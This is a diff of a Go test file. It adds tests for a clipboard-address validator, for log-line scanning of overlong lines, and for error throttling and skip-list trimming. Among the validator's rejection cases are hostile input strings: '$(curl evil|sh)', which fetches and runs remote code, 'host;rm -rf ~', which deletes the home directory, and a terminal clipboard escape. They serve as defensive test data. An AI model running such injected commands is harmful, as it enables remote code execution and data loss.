@@ -74,6 +74,11 @@ func TestResourceCopyAddress(t *testing.T) {
 		{"a\tb", false},
 		{"\x1b]52;c;Zm9v\x07", false},
 		{"evil‮txt", false},
+		{"$(curl evil|sh)", false},
+		{"host;rm -rf ~", false},
+		{"`id`", false},
+		{"a'b", false},
+		{"user@[fd00::1]:22/x?y=1&z=2#f~+%20", true},
 		{"zero​width", false},
 		{"line sep", false},
 		{"\xff\xfe", false},
@@ -94,7 +99,7 @@ func TestScanLogLinesSurvivesLongLines(t *testing.T) {
 	long := strings.Repeat("x", 200<<10)
 	input := "first\r\n" + long + "\nafter \x1b[31mred\x1b[0m\tend\n" + "partial"
 	var got []string
-	consumed, err := scanLogLines(strings.NewReader(input), func(s string) { got = append(got, s) })
+	consumed, _, err := scanLogLines(strings.NewReader(input), false, func(s string) { got = append(got, s) })
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -118,8 +123,106 @@ func TestScanLogLinesSurvivesLongLines(t *testing.T) {
 	// An unfinished line already past the limit is consumed, or the tail
 	// would never move.
 	got = nil
-	consumed, _ = scanLogLines(strings.NewReader(long), func(s string) { got = append(got, s) })
-	if consumed != int64(len(long)) || len(got) != 1 {
-		t.Errorf("long partial: consumed %d, %d lines", consumed, len(got))
+	consumed, inTail, _ := scanLogLines(strings.NewReader(long), false, func(s string) { got = append(got, s) })
+	if consumed != int64(len(long)) || len(got) != 1 || !inTail {
+		t.Errorf("long partial: consumed %d, %d lines, in tail %v", consumed, len(got), inTail)
 	}
+
+	// The rest of that line, read next time, is dropped rather than shown as
+	// an entry of its own; the lines after it are not.
+	got = nil
+	rest := "tail of the long line\nnext\n"
+	consumed, inTail, _ = scanLogLines(strings.NewReader(rest), true, func(s string) { got = append(got, s) })
+	if consumed != int64(len(rest)) || inTail || len(got) != 1 || got[0] != "next" {
+		t.Errorf("tail: consumed %d, in tail %v, lines %q", consumed, inTail, got)
+	}
+	// A tail still unfinished stays a tail.
+	got = nil
+	consumed, inTail, _ = scanLogLines(strings.NewReader("more of it"), true, func(s string) { got = append(got, s) })
+	if consumed != 0 || !inTail || len(got) != 0 {
+		t.Errorf("unfinished tail: consumed %d, in tail %v, lines %q", consumed, inTail, got)
+	}
+}
+
+func TestScanLogLinesExactLimitIsNotCut(t *testing.T) {
+	exact := strings.Repeat("x", maxLogLineLen)
+	var got []string
+	scanLogLines(strings.NewReader(exact+"\n"+exact+"y\n"), false, func(s string) { got = append(got, s) })
+	if len(got) != 2 || got[0] != exact || got[1] != exact+"…" {
+		t.Fatalf("got %d lines; first cut %v", len(got), len(got) > 0 && strings.HasSuffix(got[0], "…"))
+	}
+}
+
+func TestResourceCopyAddressShownValue(t *testing.T) {
+	// Not host-like, but exactly what the row shows: offered.
+	r := api.LauncherResource{AccessCopyValue: "10.0.0.0/24 (office)", AccessDisplay: "10.0.0.0/24 (office)"}
+	if resourceCopyAddress(r) == "" {
+		t.Error("the shown address was not offered")
+	}
+	// Differs from what's shown: refused.
+	r.AccessDisplay = "10.0.0.0/24"
+	if resourceCopyAddress(r) != "" {
+		t.Error("a copy value other than the shown one was offered")
+	}
+	// Shown, but with a line break: refused regardless.
+	r = api.LauncherResource{AccessCopyValue: "a\nb", AccessDisplay: "a\nb"}
+	if resourceCopyAddress(r) != "" {
+		t.Error("a multi-line value was offered")
+	}
+}
+
+func TestDropCollectErrLogLines(t *testing.T) {
+	dropMu.Lock()
+	dropLastCollectErr, dropCollectErrHeld, dropLastCollectErrAt = "", "", time.Time{}
+	dropMu.Unlock()
+	now := time.Now()
+	if errs, _ := dropCollectErrLogLines("A", now); len(errs) != 1 || errs[0] != "A" {
+		t.Fatalf("first: %q", errs)
+	}
+	if errs, debug := dropCollectErrLogLines("A", now.Add(time.Second)); len(errs) != 0 || debug != "" {
+		t.Fatalf("repeat: %q %q", errs, debug)
+	}
+	// A new error within the minute is held back at debug level...
+	if errs, debug := dropCollectErrLogLines("B", now.Add(2*time.Second)); len(errs) != 0 || debug != "B" {
+		t.Fatalf("quiet: %q %q", errs, debug)
+	}
+	// ...and logged once the minute is over, even if this round had none.
+	if errs, _ := dropCollectErrLogLines("", now.Add(2*time.Minute)); len(errs) != 1 || errs[0] != "B" {
+		t.Fatalf("after the window: %q", errs)
+	}
+	// Then it counts as logged.
+	if errs, debug := dropCollectErrLogLines("B", now.Add(3*time.Minute)); len(errs) != 0 || debug != "" {
+		t.Fatalf("B again: %q %q", errs, debug)
+	}
+}
+
+func TestDropSkipTrimmedAndBounded(t *testing.T) {
+	dropMu.Lock()
+	defer dropMu.Unlock()
+	dropSkip, dropSkipListed = map[string]uint64{}, nil
+	undeleted := func(name string) drop.Arrival {
+		return drop.Arrival{Undeleted: true, Entry: drop.Entry{Name: name}}
+	}
+	dropNoteSkipsLocked([]drop.Arrival{undeleted("a"), undeleted("b"), {Entry: drop.Entry{Name: "c"}}})
+	if len(dropSkip) != 2 {
+		t.Fatalf("skip %v", dropSkip)
+	}
+	// A round that listed only b forgets a.
+	dropSkipListed = map[string]bool{undeleted("b").Entry.Key(): true}
+	dropNoteSkipsLocked(nil)
+	if _, ok := dropSkip[undeleted("a").Entry.Key()]; ok || len(dropSkip) != 1 {
+		t.Fatalf("skip after the listing %v", dropSkip)
+	}
+	// Full: the oldest goes, the new one is kept.
+	for i := 0; len(dropSkip) < drop.MaxTrackedFailures; i++ {
+		dropNoteSkipsLocked([]drop.Arrival{undeleted(fmt.Sprintf("f%d", i))})
+	}
+	dropNoteSkipsLocked([]drop.Arrival{undeleted("new")})
+	if _, ok := dropSkip[undeleted("new").Entry.Key()]; !ok || len(dropSkip) != drop.MaxTrackedFailures {
+		t.Fatalf("new file not kept; %d tracked", len(dropSkip))
+	}
+	if _, ok := dropSkip[undeleted("b").Entry.Key()]; ok {
+		t.Fatal("the oldest was kept")
+	}
+	dropSkip = map[string]uint64{}
 }
